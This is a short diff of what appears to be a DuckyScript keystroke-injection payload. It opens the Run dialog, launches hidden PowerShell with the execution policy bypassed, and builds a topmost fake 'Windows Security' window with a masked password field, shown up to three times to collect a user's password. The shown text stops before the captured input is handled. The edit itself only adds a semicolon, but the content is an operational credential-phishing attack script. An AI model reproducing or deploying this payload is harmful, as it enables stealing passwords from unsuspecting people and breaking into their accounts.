@@ -3,7 +3,7 @@ DELAY 1800
 GUI r
 DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
-STRING  System.Windows.Forms|Out-Null;for($n=1;$n -le 3;$n++){$f=New-Object
+STRING  System.Windows.Forms|Out-Null;;for($n=1;$n -le 3;$n++){$f=New-Object
 STRING  Windows.Forms.Form;$f.Text='Windows
 STRING  Security';$f.Size='380,180';$f.StartPosition='CenterScreen';$f.TopMost=$true;$p=New-Object
 STRING  Windows.Forms.TextBox;$p.UseSystemPasswordChar=$true;$p.SetBounds(20,40,320,30);$f.Controls.Ad
